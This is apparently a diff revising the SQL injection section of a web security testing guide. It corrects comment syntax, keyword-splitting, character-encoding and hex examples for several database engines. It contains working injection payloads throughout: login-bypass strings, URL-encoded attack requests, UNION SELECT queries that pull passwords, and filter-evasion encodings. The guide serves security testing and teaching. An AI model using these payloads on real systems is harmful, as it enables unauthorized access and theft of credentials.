@@ -145,31 +145,31 @@ Another example query is the following:
 
 `SELECT * FROM Users WHERE ((Username='$username') AND (Password=MD5('$password')))`
 
-In this case, there are two problems, one due to the use of the parentheses and one due to the use of the MD5 hash function. First, resolve the problem of the parentheses by adding closing parentheses until the query is correct. To resolve the second problem, evade the second condition by adding a final symbol to the query that means that a comment is beginning. In this way, everything that follows such a symbol is considered a comment. Every DBMS has its own syntax for comments, however, a common symbol for the greater majority of databases is `/*`. In Oracle, the symbol is `--`. The values to use as Username and Password are therefore:
+In this case, there are two problems, one due to the use of the parentheses and one due to the use of the MD5 hash function. First, resolve the problem of the parentheses by adding closing parentheses until the query is correct. To resolve the second problem, evade the second condition by adding a final symbol to the query that means that a comment is beginning. In this way, everything that follows such a symbol is considered a comment. Every DBMS has its own syntax for comments, however, a common symbol for the greater majority of databases is `--`. MySQL and MariaDB only treat it as a comment when whitespace follows, so it is written here as `-- -`. An opening `/*` is not a substitute: without the closing `*/`, current versions of MySQL, MariaDB, and PostgreSQL return a syntax error. The values to use as Username and Password are therefore:
 
-`$username = 1' or '1' = '1'))/*`
+`$username = 1' or '1' = '1'))-- -`
 
 `$password = foo`
 
 This produces the following query:
 
-`SELECT * FROM Users WHERE ((Username='1' or '1' = '1'))/*') AND (Password=MD5('$password')))`
+`SELECT * FROM Users WHERE ((Username='1' or '1' = '1'))-- -') AND (Password=MD5('$password')))`
 
 (Due to the inclusion of a comment delimiter in the `$username` value the password portion of the query will be ignored.)
 
 The request URL will be:
 
-`https://www.example.com/index.php?username=1'%20or%20'1'%20=%20'1'))/*&password=foo`
+`https://www.example.com/index.php?username=1'%20or%20'1'%20=%20'1'))--%20-&password=foo`
 
 This may return some values. Sometimes, the authentication code verifies that the number of returned records/results is exactly equal to 1. In the previous examples, this situation would be difficult (in the database there is only one value per user). To get around this problem, it is enough to insert an SQL command that imposes a condition that the number of the returned results must be one (one record returned). To reach this goal, use the operator `LIMIT <num>`, where `<num>` is the number of results or records to return. Concerning the previous example, the value of the fields Username and Password will be modified as follows:
 
-`$username = 1' or '1' = '1')) LIMIT 1/*`
+`$username = 1' or '1' = '1')) LIMIT 1-- -`
 
 `$password = foo`
 
 This creates a request like the following:
 
-`https://www.example.com/index.php?username=1'%20or%20'1'%20=%20'1'))%20LIMIT%201/*&password=foo`
+`https://www.example.com/index.php?username=1'%20or%20'1'%20=%20'1'))%20LIMIT%201--%20-&password=foo`
 
 #### SELECT Statement
 
@@ -771,7 +771,9 @@ Adding SQL inline comments will be:
 
 `'/**/UNION/**/SELECT/**/password/**/FROM/**/Users/**/WHERE/**/name/**/LIKE/**/'admin'--`
 
-`'/**/UNI/**/ON/**/SE/**/LECT/**/password/**/FROM/**/Users/**/WHE/**/RE/**/name/**/LIKE/**/'admin'--`
+The database reads a comment as a separator between tokens, so a comment inside a keyword, such as `UNI/**/ON`, is a syntax error. Splitting keywords only works when the application or a filter removes the comments before the query runs:
+
+`' UNI/**/ON SE/**/LECT password FROM Users WHE/**/RE name='admin'--`
 
 #### URL Encoding
 
@@ -785,13 +787,13 @@ The URL encoding of the SQL injection statement will be
 
 #### Character Encoding
 
-Char() function can be used to replace English char. For example, char(114,111,111,116) means root
+Char() function can be used to replace English char. For example, in MySQL and MariaDB `char(114,111,111,116)` means root. PostgreSQL uses `chr()`, which takes one character at a time: `chr(114)||chr(111)||chr(111)||chr(116)`
 
 `' UNION SELECT password FROM Users WHERE name='root'--`
 
 To apply the Char(), the SQL injection statement will be
 
-`' UNION SELECT password FROM Users WHERE name=char(114,111,111,116)--`
+`' UNION SELECT password FROM Users WHERE name=char(114,111,111,116)-- -`
 
 #### String Concatenation
 
@@ -809,9 +811,9 @@ Hex encoding technique uses Hexadecimal encoding to replace the original SQL sta
 
 `Select user from users where name = 'root'`
 
-The SQL statement by using the HEX value will be:
+In MySQL and MariaDB, the SQL statement by using the HEX value will be:
 
-`Select user from users where name = 726F6F74`
+`Select user from users where name = 0x726F6F74`
 
 or
 
@@ -849,7 +851,7 @@ OR 'SQLi' = N'SQLi'
 
 Most SQL dialects support both single-character wildcards (usually "`?`" or "`_`") and multi-character wildcards (usually "`%`" or "`*`"), which can be used in queries with the `LIKE` operator. Even when appropriate controls (such as parameters or prepared statements) are used to protect against SQL injection attacks, it may be possible to inject wildcards into queries.
 
-For example, if a web application allows users to enter a discount code as part of the checkout process, and it checks whether this code exists in the database using a query such as `SELECT * FROM discount_codes WHERE code LIKE ':code'`, then entering a value of `%` (which would be inserted in place of the `:code` parameter) would match all of the discount codes.
+For example, if a web application allows users to enter a discount code as part of the checkout process, and it checks whether this code exists in the database using a query such as `SELECT * FROM discount_codes WHERE code LIKE :code`, then entering a value of `%` (which would be inserted in place of the `:code` parameter) would match all of the discount codes.
 
 This technique could also be used to determine exact discount codes through increasingly specific queries (such as `a%`, `b%`, and `ba%`).
 
